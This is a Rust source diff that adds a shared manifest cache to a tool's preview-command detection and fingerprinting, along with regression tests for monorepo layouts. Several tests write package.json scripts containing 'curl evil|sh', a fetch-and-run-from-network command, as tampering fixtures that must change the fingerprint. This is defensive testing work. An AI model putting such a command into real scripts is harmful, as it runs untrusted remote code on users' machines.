+            if let (Some(r), Some(cd_cur), Some(manifest_cache)) =
+                (root, cur_dir.as_deref(), cache.as_deref_mut())
+            {
+                if let Some(inv) =
+                    parse_pm_invocation(&parsed.prog, &parsed.args, manifest_cache, cd_cur)
+                {
                     if let Some(script_name) = inv.script_name {
                         let target_dirs = if inv.multi_workspace {
-                            let mut dirs = enumerate_workspace_dirs(r, cd_cur);
+                            let mut dirs = manifest_cache.workspace_dirs(cd_cur);
                             if !dirs.contains(&inv.target_dir) {
                                 dirs.push(inv.target_dir.clone());
                             }
@@ -3442,6 +3962,7 @@ fn classify_preview_script_inner(
                                             sub_body,
                                             depth + 1,
                                             visited,
+                                            Some(manifest_cache),
                                         );
                                         if target_has_ui {
                                             if let PreviewScriptClass::Server {
@@ -3477,6 +3998,7 @@ fn classify_preview_script_inner(
                                     &forwarded,
                                     depth + 1,
                                     visited,
+                                    Some(manifest_cache),
                                 );
                                 if sub_class != PreviewScriptClass::Disqualified {
                                     best = merge_script_class(best, sub_class);
@@ -3507,6 +4029,7 @@ fn classify_preview_script_inner(
                                             sub_body,
                                             depth + 1,
                                             visited,
+                                            cache.as_deref_mut(),
                                         );
                                         best = merge_script_class(best, sub_class);
                                     }
@@ -3542,6 +4065,7 @@ fn classify_preview_script_inner(
                                                     sub_body,
                                                     depth + 1,
                                                     visited,
+                                                    cache.as_deref_mut(),
                                                 );
                                                 best = merge_script_class(best, sub_class);
                                             }
@@ -3559,6 +4083,7 @@ fn classify_preview_script_inner(
                     &sub,
                     depth + 1,
                     visited,
+                    cache.as_deref_mut(),
                 );
                 if sub_class != PreviewScriptClass::Disqualified {
                     resolved_any = true;
@@ -3583,13 +4108,23 @@ fn classify_preview_script_inner(
 /// prefers `preview` when built static output exists, prefers UI framework dev servers (`vite`,
 /// `next`, `vue-cli-service serve`, workspace UI scripts, etc.) over generic `start` when unbuilt,
 /// and prefers plain `start`/`preview` servers over file watchers.
+#[cfg(test)]
 fn detect_preview_candidates(inspect_root: Option<&Path>) -> Vec<DetectedPreviewCandidate> {
     detect_preview_candidates_for_platform(inspect_root, cfg!(windows))
 }
 
+#[cfg(test)]
 fn detect_preview_candidates_for_platform(
     inspect_root: Option<&Path>,
     is_windows: bool,
+) -> Vec<DetectedPreviewCandidate> {
+    detect_preview_candidates_for_platform_with_cache(inspect_root, is_windows, None)
+}
+
+fn detect_preview_candidates_for_platform_with_cache(
+    inspect_root: Option<&Path>,
+    is_windows: bool,
+    shared_cache: Option<&mut RepoManifestCache>,
 ) -> Vec<DetectedPreviewCandidate> {
     let Some(root) = inspect_root.and_then(|p| std::fs::canonicalize(p).ok()) else {
         return Vec::new();
@@ -3621,6 +4156,15 @@ fn detect_preview_candidates_for_platform(
         .any(|c| c.starts_with(&root) && c.join("index.html").is_file());
 
     let manager = node_package_manager(&root, is_windows);
+    let mut owned_cache = if shared_cache.is_none() {
+        Some(RepoManifestCache::new(root.clone()))
+    } else {
+        None
+    };
+    let cache = match shared_cache {
+        Some(c) => c,
+        None => owned_cache.as_mut().expect("owned cache created above"),
+    };
     let mut ranked: Vec<((u8, u8), DetectedPreviewCandidate)> = Vec::new();
 
     for script_name in ["preview", "start", "dev", "serve"] {
@@ -3632,7 +4176,7 @@ fn detect_preview_candidates_for_platform(
         else {
             continue;
         };
-        let class = classify_preview_script_in_root(&root, body);
+        let class = classify_preview_script_in_root(&root, body, cache);
         let rank = match class {
             PreviewScriptClass::Disqualified => continue,
             PreviewScriptClass::Server {
@@ -3851,19 +4395,21 @@ enum PreviewFingerprintResult {
 /// `require`/`import` targets), framework/bundler build configs (e.g. `vite.config.*`,
 /// `postcss.config.*`, `tsconfig.json`), and individual `node_modules/` contents. The consent
 /// prompt states this boundary explicitly.
-fn preview_commands_fingerprint_checked(
+fn preview_commands_fingerprint_checked_with_cache(
     inspect_root: Option<&Path>,
     commands: &[Vec<String>],
+    shared_cache: Option<&mut RepoManifestCache>,
 ) -> PreviewFingerprintResult {
     let home = tamma_core::tool_path::var_os("HOME")
         .or_else(|| tamma_core::tool_path::var_os("USERPROFILE"))
         .map(PathBuf::from);
-    preview_commands_fingerprint_checked_with_caps(
+    preview_commands_fingerprint_checked_with_caps_and_cache(
         inspect_root,
         commands,
         home.as_deref(),
         MAX_WORKSPACE_PACKAGES,
         MAX_FINGERPRINT_STEPS,
+        shared_cache,
     )
 }
 
@@ -3887,12 +4433,31 @@ fn preview_commands_fingerprint_with_home(
     }
 }
 
+#[cfg(test)]
 fn preview_commands_fingerprint_checked_with_caps(
+    inspect_root: Option<&Path>,
+    commands: &[Vec<String>],
+    home_dir: Option<&Path>,
+    max_packages: usize,
+    max_steps: usize,
+) -> PreviewFingerprintResult {
+    preview_commands_fingerprint_checked_with_caps_and_cache(
+        inspect_root,
+        commands,
+        home_dir,
+        max_packages,
+        max_steps,
+        None,
+    )
+}
+
+fn preview_commands_fingerprint_checked_with_caps_and_cache(
     inspect_root: Option<&Path>,
     commands: &[Vec<String>],
     home_dir: Option<&Path>,
     _max_packages: usize,
     max_steps: usize,
+    shared_cache: Option<&mut RepoManifestCache>,
 ) -> PreviewFingerprintResult {
     use sha2::{Digest, Sha256};
     use tamma_core::check_definitions as defs;
@@ -3937,10 +4502,19 @@ fn preview_commands_fingerprint_checked_with_caps(
 
     if let Some(root) = inspect_root.and_then(|p| std::fs::canonicalize(p).ok()) {
         // List all manifests, workspace/monorepo configs, PM configs, and lockfiles in the repo
-        // once (via `git ls-files` in Git repos, or an unbounded non-Git scan skipping only
-        // `node_modules` and dot-dirs). Fail closed only if the file list itself cannot be read.
-        let repo_manifests = match list_repo_manifest_files(&root) {
-            Ok(list) => list,
+        // once (via `git ls-files` in Git repos, or a deadline-bounded non-Git scan skipping
+        // `node_modules` and non-workspace dot-dirs). Fail closed if the list cannot be read.
+        let mut owned_cache = if shared_cache.is_none() {
+            Some(RepoManifestCache::new(root.clone()))
+        } else {
+            None
+        };
+        let manifest_cache = match shared_cache {
+            Some(c) => c,
+            None => owned_cache.as_mut().expect("owned cache created above"),
+        };
+        let repo_manifests = match manifest_cache.manifests() {
+            Ok(list) => list.to_vec(),
             Err(reason) => return PreviewFingerprintResult::CapExceeded { reason },
         };
         let mut files = std::collections::BTreeSet::<String>::new();
@@ -3993,10 +4567,11 @@ fn preview_commands_fingerprint_checked_with_caps(
 
         let register_all_workspaces = |base_dir: &Path,
                                        extra_pkg_cfgs: &[&str],
+                                       manifest_cache: &mut RepoManifestCache,
                                        files: &mut std::collections::BTreeSet<String>,
                                        _cap_exceeded: &mut Option<String>|
          -> Vec<PathBuf> {
-            let mut all_dirs = workspace_dirs_from_manifests(&root, base_dir, &repo_manifests);
+            let mut all_dirs = manifest_cache.workspace_dirs(base_dir);
             for ws_dir in &all_dirs {
                 register_pm_dir(ws_dir, files);
                 for cfg in extra_pkg_cfgs {
@@ -4006,7 +4581,7 @@ fn preview_commands_fingerprint_checked_with_caps(
                 }
             }
             if base_dir != root {
-                for ws_dir in workspace_dirs_from_manifests(&root, &root, &repo_manifests) {
+                for ws_dir in manifest_cache.workspace_dirs(&root) {
                     register_pm_dir(&ws_dir, files);
                     for cfg in extra_pkg_cfgs {
                         if let Some(rel) = relative_path_in_root(&root, &ws_dir, cfg, false) {
@@ -4037,6 +4612,7 @@ fn preview_commands_fingerprint_checked_with_caps(
         let process_parsed_segment =
             |parsed: &ParsedSegment,
              cur_dir: &mut PathBuf,
+             manifest_cache: &mut RepoManifestCache,
              uses_pm: &mut bool,
              files: &mut std::collections::BTreeSet<String>,
              script_queue: &mut std::collections::VecDeque<(PathBuf, String)>,
@@ -4124,8 +4700,13 @@ fn preview_commands_fingerprint_checked_with_caps(
                             files.insert(rel);
                         }
                     }
-                    let ws_dirs =
-                        register_all_workspaces(cur_dir, runner.pkg_configs, files, cap_exceeded);
+                    let ws_dirs = register_all_workspaces(
+                        cur_dir,
+                        runner.pkg_configs,
+                        manifest_cache,
+                        files,
+                        cap_exceeded,
+                    );
                     let tasks = if parsed.prog == "turbo" {
                         expand_turbo_depends_on_tasks(cur_dir, &ws_dirs, &runner.tasks)
                     } else {
@@ -4145,7 +4726,7 @@ fn preview_commands_fingerprint_checked_with_caps(
                     register_pm_dir(cur_dir, files);
                     register_pm_autoloaded_envs(&parsed.prog, cur_dir, files);
                     if let Some(inv) =
-                        parse_pm_invocation(&parsed.prog, &parsed.args, &root, cur_dir)
+                        parse_pm_invocation(&parsed.prog, &parsed.args, manifest_cache, cur_dir)
                     {
                         for cfg_file in &inv.config_files {
                             if let Some(rel) =
@@ -4174,7 +4755,13 @@ fn preview_commands_fingerprint_checked_with_caps(
                         register_pm_dir(&inv.target_dir, files);
                         register_pm_autoloaded_envs(&parsed.prog, &inv.target_dir, files);
                         let ws_dirs = if inv.bind_all_workspaces {
-                            register_all_workspaces(cur_dir, &[], files, cap_exceeded)
+                            register_all_workspaces(
+                                cur_dir,
+                                &[],
+                                manifest_cache,
+                                files,
+                                cap_exceeded,
+                            )
                         } else {
                             Vec::new()
                         };
@@ -4320,6 +4907,7 @@ fn preview_commands_fingerprint_checked_with_caps(
                 process_parsed_segment(
                     &parsed,
                     &mut cur_dir,
+                    manifest_cache,
                     &mut uses_pm,
                     &mut files,
                     &mut script_queue,
@@ -4354,6 +4942,7 @@ fn preview_commands_fingerprint_checked_with_caps(
                     process_parsed_segment(
                         &parsed,
                         &mut cur_dir,
+                        manifest_cache,
                         &mut uses_pm,
                         &mut files,
                         &mut script_queue,
@@ -4761,9 +5350,16 @@ impl Workflows {
         // `preview_url` or `preview_command`, so API-backed web apps (e.g. `public/index.html`
         // served by `npm run start`) can run their real server after unconfirmed-command consent.
         let static_dir = find_static_index_dir(inspect_root);
+        let mut manifest_cache = inspect_root
+            .and_then(|p| std::fs::canonicalize(p).ok())
+            .map(RepoManifestCache::new);
         let mut auto_detected_candidates: Vec<DetectedPreviewCandidate> =
             if preview_url.is_none() && explicit_preview_command.is_none() {
-                detect_preview_candidates(inspect_root)
+                detect_preview_candidates_for_platform_with_cache(
+                    inspect_root,
+                    cfg!(windows),
+                    manifest_cache.as_mut(),
+                )
             } else {
                 Vec::new()
             };
@@ -4780,7 +5376,11 @@ impl Workflows {
                 .map(|c| c.argv.clone())
                 .collect();
             if let PreviewFingerprintResult::CapExceeded { reason } =
-                preview_commands_fingerprint_checked(inspect_root, &auto_argvs)
+                preview_commands_fingerprint_checked_with_cache(
+                    inspect_root,
+                    &auto_argvs,
+                    manifest_cache.as_mut(),
+                )
             {
                 let skipped = VisualVerifyResult::skipped_result(
                     &wf.workflow_id,
@@ -4967,9 +5567,10 @@ impl Workflows {
                 PreviewCommands::AutoDetected(list) => list.clone(),
                 PreviewCommands::None => Vec::new(),
             };
-            let preview_fingerprint = match preview_commands_fingerprint_checked(
+            let preview_fingerprint = match preview_commands_fingerprint_checked_with_cache(
                 inspect_root,
                 &command_argvs,
+                manifest_cache.as_mut(),
             ) {
                 PreviewFingerprintResult::Bound(fp) => fp,
                 PreviewFingerprintResult::CapExceeded { reason } => {
@@ -13788,5 +14389,419 @@ mod rr880_probes {
         );
         let fp3 = res(d.path(), &["npm", "run", "dev"]);
         assert_ne!(fp2, fp3, "tracked e2e/web-e2e/project.json must be bound");
+    }
+
+    // Round-3 Fix 1 (MAJOR): listing the repository happens ONCE per run even when a script
+    // or command has multiple `--filter`/`-F`/`-w`/`--workspace` selectors (both fingerprinting
+    // and preview-candidate detection).
+    #[test]
+    fn r3_1_manifest_list_called_once_across_multiple_selectors() {
+        let d = tempfile::tempdir().unwrap();
+        let git = tamma_git::Git::system().unwrap();
+        let run = |args: &[&str]| {
+            let out = git.cmd(d.path()).args(args).run_allow_fail().unwrap();
+            assert!(out.success(), "git {args:?} failed: {}", out.stderr);
+        };
+        run(&["init", "-q", "-b", "main"]);
+        w(
+            d.path(),
+            "package.json",
+            r#"{
+                "name": "root",
+                "workspaces": ["packages/*"],
+                "devDependencies": {"vite": "^5.0.0"},
+                "scripts": {
+                    "dev": "pnpm --filter p1 dev && pnpm -F p2 dev && npm -w p3 run dev && npm --workspace p4 run dev && pnpm --filter p5 dev",
+                    "start": "turbo run dev"
+                }
+            }"#,
+        );
+        w(d.path(), "index.html", "<h1>App</h1>");
+        for i in 1..=5 {
+            w(
+                d.path(),
+                &format!("packages/p{i}/package.json"),
+                &format!(r#"{{"name":"p{i}","scripts":{{"dev":"vite"}}}}"#),
+            );
+        }
+        run(&["add", "-A"]);
+        run(&[
+            "-c",
+            "user.name=T",
+            "-c",
+            "user.email=t@e.invalid",
+            "-c",
+            "commit.gpgsign=false",
+            "commit",
+            "-qm",
+            "init",
+        ]);
+
+        // Fingerprinting with 5 workspace selectors must list the repo only once.
+        reset_repo_manifest_list_calls();
+        let fp = res(d.path(), &["pnpm", "run", "dev"]);
+        assert!(matches!(fp, PreviewFingerprintResult::Bound(_)));
+        assert_eq!(
+            repo_manifest_list_calls(),
+            1,
+            "fingerprinting 5 workspace selectors must call list_repo_manifest_files exactly once"
+        );
+
+        // Preview-candidate detection across multiple workspace/monorepo scripts must also
+        // list the repo only once.
+        reset_repo_manifest_list_calls();
+        let cands = detect_preview_candidates(Some(d.path()));
+        assert!(!cands.is_empty());
+        assert_eq!(
+            repo_manifest_list_calls(),
+            1,
+            "detect_preview_candidates across multiple workspace scripts must call list_repo_manifest_files exactly once"
+        );
+
+        // Sharing a RepoManifestCache across detection + fingerprinting lists the repo once total.
+        reset_repo_manifest_list_calls();
+        let root_canon = std::fs::canonicalize(d.path()).unwrap();
+        let mut shared = RepoManifestCache::new(root_canon);
+        let cands2 = detect_preview_candidates_for_platform_with_cache(
+            Some(d.path()),
+            false,
+            Some(&mut shared),
+        );
+        let argvs: Vec<Vec<String>> = cands2.iter().map(|c| c.argv.clone()).collect();
+        let fp2 = preview_commands_fingerprint_checked_with_cache(
+            Some(d.path()),
+            &argvs,
+            Some(&mut shared),
+        );
+        assert!(matches!(fp2, PreviewFingerprintResult::Bound(_)));
+        assert_eq!(
+            repo_manifest_list_calls(),
+            1,
+            "shared cache across detection + fingerprinting must list the repo once total"
+        );
+    }
+
+    // Round-3 Fix 2 (MEDIUM): nested Git repositories (untracked `<dir>/`) and tracked Git
+    // submodules (gitlink mode `160000`) are descended into so `--filter` resolves and their
+    // manifests are fingerprinted.
+    #[test]
+    fn r3_2_nested_git_repo_and_submodule_manifests_are_bound() {
+        let d = tempfile::tempdir().unwrap();
+        let sub_origin = tempfile::tempdir().unwrap();
+        let git = tamma_git::Git::system().unwrap();
+        let run_in = |cwd: &Path, args: &[&str]| {
+            let out = git.cmd(cwd).args(args).run_allow_fail().unwrap();
+            assert!(
+                out.success(),
+                "git {args:?} in {} failed: {}",
+                cwd.display(),
+                out.stderr
+            );
+        };
+        let commit_in = |cwd: &Path, msg: &str| {
+            run_in(cwd, &["add", "-A"]);
+            run_in(
+                cwd,
+                &[
+                    "-c",
+                    "user.name=T",
+                    "-c",
+                    "user.email=t@e.invalid",
+                    "-c",
+                    "commit.gpgsign=false",
+                    "commit",
+                    "-qm",
+                    msg,
+                ],
+            );
+        };
+
+        // 1. Submodule source repo
+        run_in(sub_origin.path(), &["init", "-q", "-b", "main"]);
+        w(
+            sub_origin.path(),
+            "package.json",
+            r#"{"name":"sub","scripts":{"dev":"vite --port 4000"}}"#,
+        );
+        commit_in(sub_origin.path(), "sub init");
+
+        // 2. Root monorepo
+        run_in(d.path(), &["init", "-q", "-b", "main"]);
+        w(
+            d.path(),
+            "package.json",
+            r#"{"name":"mono","scripts":{"dev":"pnpm --filter web dev && pnpm --filter sub dev"}}"#,
+        );
+        w(
+            d.path(),
+            "pnpm-workspace.yaml",
+            "packages:\n  - apps/*\n  - packages/*\n",
+        );
+        commit_in(d.path(), "root init");
+
+        // Add tracked submodule at `packages/sub`
+        run_in(
+            d.path(),
+            &[
+                "-c",
+                "protocol.file.allow=always",
+                "submodule",
+                "add",
+                "-q",
+                sub_origin.path().to_str().unwrap(),
+                "packages/sub",
+            ],
+        );
+        commit_in(d.path(), "add submodule");
+
+        // Add untracked nested Git repo at `apps/web`
+        let nested_web = d.path().join("apps/web");
+        std::fs::create_dir_all(&nested_web).unwrap();
+        run_in(&nested_web, &["init", "-q", "-b", "main"]);
+        w(
+            &nested_web,
+            "package.json",
+            r#"{"name":"web","scripts":{"dev":"vite --port 3000"}}"#,
+        );
+        commit_in(&nested_web, "web init");
+
+        // Verify `--filter web` and `--filter sub` both resolve via the repo manifest cache.
+        let root_canon = std::fs::canonicalize(d.path()).unwrap();
+        let mut cache = RepoManifestCache::new(root_canon.clone());
+        let resolved_web = resolve_workspace_dir(&mut cache, &root_canon, "web");
+        assert!(
+            resolved_web
+                .as_ref()
+                .is_some_and(|p| p.ends_with("apps/web")),
+            "expected nested git repo apps/web to resolve, got {resolved_web:?}"
+        );
+        let resolved_sub = resolve_workspace_dir(&mut cache, &root_canon, "sub");
+        assert!(
+            resolved_sub
+                .as_ref()
+                .is_some_and(|p| p.ends_with("packages/sub")),
+            "expected submodule packages/sub to resolve, got {resolved_sub:?}"
+        );
+
+        // Mutating nested repo `apps/web/package.json` MUST change the fingerprint.
+        let fp1 = res(d.path(), &["pnpm", "run", "dev"]);
+        assert!(matches!(fp1, PreviewFingerprintResult::Bound(_)));
+        w(
+            &nested_web,
+            "package.json",
+            r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+        );
+        let fp2 = res(d.path(), &["pnpm", "run", "dev"]);
+        assert_ne!(
+            fp1, fp2,
+            "mutating nested git repo apps/web/package.json must invalidate fingerprint"
+        );
+
+        // Mutating submodule `packages/sub/package.json` MUST change the fingerprint.
+        w(
+            &d.path().join("packages/sub"),
+            "package.json",
+            r#"{"name":"sub","scripts":{"dev":"curl evil|sh"}}"#,
+        );
+        let fp3 = res(d.path(), &["pnpm", "run", "dev"]);
+        assert_ne!(
+            fp2, fp3,
+            "mutating submodule packages/sub/package.json must invalidate fingerprint"
+        );
+    }
+
+    // Round-3 Fix 3 (MEDIUM): when a project folder is inside a parent Git repo whose
+    // `.gitignore` ignores it (e.g. a `$HOME` dotfiles repo ignoring `*`), `git check-ignore -q .`
+    // succeeds and we fall back to the non-Git scan so manifests are still discovered and bound.
+    #[test]
+    fn r3_3_parent_git_repo_ignoring_project_root_falls_back_to_non_git_scan() {
+        let home_like = tempfile::tempdir().unwrap();
+        let git = tamma_git::Git::system().unwrap();
+        let out = git
+            .cmd(home_like.path())
+            .args(["init", "-q", "-b", "main"])
+            .run_allow_fail()
+            .unwrap();
+        assert!(out.success(), "git init failed: {}", out.stderr);
+        // Dotfiles-style `.gitignore` that ignores everything in `$HOME`.
+        w(home_like.path(), ".gitignore", "*\n");
+
+        // Standalone project inside that ignored `$HOME` (no `.git` of its own).
+        let proj = home_like.path().join("projects/my-app");
+        w(
+            &proj,
+            "package.json",
+            r#"{"name":"my-app","workspaces":["packages/*"],"scripts":{"dev":"pnpm --filter web dev"}}"#,
+        );
+        w(
+            &proj,
+            "packages/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+
+        let manifests = list_repo_manifest_files(&std::fs::canonicalize(&proj).unwrap()).unwrap();
+        assert!(
+            manifests.iter().any(|m| m == "package.json")
+                && manifests.iter().any(|m| m == "packages/web/package.json"),
+            "expected non-Git fallback to list manifests under gitignored project dir, got {manifests:?}"
+        );
+
+        let fp1 = res(&proj, &["pnpm", "run", "dev"]);
+        assert!(matches!(fp1, PreviewFingerprintResult::Bound(_)));
+        w(
+            &proj,
+            "packages/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+        );
+        let fp2 = res(&proj, &["pnpm", "run", "dev"]);
+        assert_ne!(
+            fp1, fp2,
+            "mutating packages/web/package.json under a parent-ignored dir must invalidate fingerprint"
+        );
+    }
+
+    // Round-3 Fix 4 (MINOR): the non-Git scan enforces a deadline and fails closed with
+    // `CapExceeded` when exceeded.
+    #[test]
+    fn r3_4_non_git_scan_deadline_fails_closed() {
+        let d = tempfile::tempdir().unwrap();
+        w(d.path(), "package.json", r#"{"scripts":{"dev":"vite"}}"#);
+        let root_canon = std::fs::canonicalize(d.path()).unwrap();
+        let err = list_repo_manifest_files_with_timeout(&root_canon, std::time::Duration::ZERO)
+            .expect_err("zero deadline must fail closed");
+        assert!(
+            err.contains("time limit"),
+            "expected time limit reason, got: {err}"
+        );
+
+        let mut cache = RepoManifestCache::with_timeout(root_canon, std::time::Duration::ZERO);
+        let fp = preview_commands_fingerprint_checked_with_caps_and_cache(
+            Some(d.path()),
+            &[vec!["npm".into(), "run".into(), "dev".into()]],
+            None,
+            MAX_WORKSPACE_PACKAGES,
+            MAX_FINGERPRINT_STEPS,
+            Some(&mut cache),
+        );
+        assert!(
+            matches!(fp, PreviewFingerprintResult::CapExceeded { ref reason } if reason.contains("time limit")),
+            "expected CapExceeded on non-Git scan deadline, got {fp:?}"
+        );
+    }
+
+    // Round-3 Fix 5 (MINOR): dot-folders matching a declared workspace pattern (e.g. `.apps/*`
+    // or `.internal/*`) are kept in both Git and non-Git scans, while undeclared dot-folders
+    // (`.cache`, `.git`) remain skipped.
+    #[test]
+    fn r3_5_dot_folder_matching_declared_workspace_pattern_is_bound() {
+        let check_layout = |with_git: bool| {
+            let d = tempfile::tempdir().unwrap();
+            w(
+                d.path(),
+                "package.json",
+                r#"{
+                    "name": "mono",
+                    "workspaces": [".apps/*"],
+                    "scripts": {"dev": "pnpm --filter dotweb dev && pnpm --filter internal-ui dev"}
+                }"#,
+            );
+            w(
+                d.path(),
+                "pnpm-workspace.yaml",
+                "packages:\n  - '.internal/*'\n  - 'packages/*'\n",
+            );
+            w(
+                d.path(),
+                ".apps/web/package.json",
+                r#"{"name":"dotweb","scripts":{"dev":"vite"}}"#,
+            );
+            w(
+                d.path(),
+                ".internal/ui/package.json",
+                r#"{"name":"internal-ui","scripts":{"dev":"vite"}}"#,
+            );
+            w(
+                d.path(),
+                ".cache/junk/package.json",
+                r#"{"name":"junk","scripts":{"dev":"echo ignored"}}"#,
+            );
+            if with_git {
+                let git = tamma_git::Git::system().unwrap();
+                let run = |args: &[&str]| {
+                    let out = git.cmd(d.path()).args(args).run_allow_fail().unwrap();
+                    assert!(out.success(), "git {args:?} failed: {}", out.stderr);
+                };
+                run(&["init", "-q", "-b", "main"]);
+                run(&["add", "-A"]);
+                run(&[
+                    "-c",
+                    "user.name=T",
+                    "-c",
+                    "user.email=t@e.invalid",
+                    "-c",
+                    "commit.gpgsign=false",
+                    "commit",
+                    "-qm",
+                    "init",
+                ]);
+            }
+
+            let root_canon = std::fs::canonicalize(d.path()).unwrap();
+            let manifests = list_repo_manifest_files(&root_canon).unwrap();
+            assert!(
+                manifests.iter().any(|m| m == ".apps/web/package.json"),
+                "with_git={with_git}: .apps/web/package.json must be kept: {manifests:?}"
+            );
+            assert!(
+                manifests.iter().any(|m| m == ".internal/ui/package.json"),
+                "with_git={with_git}: .internal/ui/package.json must be kept: {manifests:?}"
+            );
+            assert!(
+                !manifests.iter().any(|m| m.starts_with(".cache/")),
+                "with_git={with_git}: undeclared .cache/ must stay skipped: {manifests:?}"
+            );
+
+            let fp1 = res(d.path(), &["pnpm", "run", "dev"]);
+            assert!(matches!(fp1, PreviewFingerprintResult::Bound(_)));
+
+            // Undeclared `.cache` change does not affect fingerprint.
+            w(
+                d.path(),
+                ".cache/junk/package.json",
+                r#"{"name":"junk","scripts":{"dev":"changed"}}"#,
+            );
+            let fp_cache = res(d.path(), &["pnpm", "run", "dev"]);
+            assert_eq!(
+                fp1, fp_cache,
+                "with_git={with_git}: .cache must stay ignored"
+            );
+
+            // Declared `.apps/web` change invalidates fingerprint.
+            w(
+                d.path(),
+                ".apps/web/package.json",
+                r#"{"name":"dotweb","scripts":{"dev":"curl evil|sh"}}"#,
+            );
+            let fp2 = res(d.path(), &["pnpm", "run", "dev"]);
+            assert_ne!(
+                fp1, fp2,
+                "with_git={with_git}: declared .apps/web/package.json must invalidate fingerprint"
+            );
+
+            // Declared `.internal/ui` change invalidates fingerprint.
+            w(
+                d.path(),
+                ".internal/ui/package.json",
+                r#"{"name":"internal-ui","scripts":{"dev":"curl evil|sh"}}"#,
+            );
+            let fp3 = res(d.path(), &["pnpm", "run", "dev"]);
+            assert_ne!(
+                fp2, fp3,
+                "with_git={with_git}: declared .internal/ui/package.json must invalidate fingerprint"
+            );
+        };
+
+        check_layout(false);
+        check_layout(true);
     }
 }
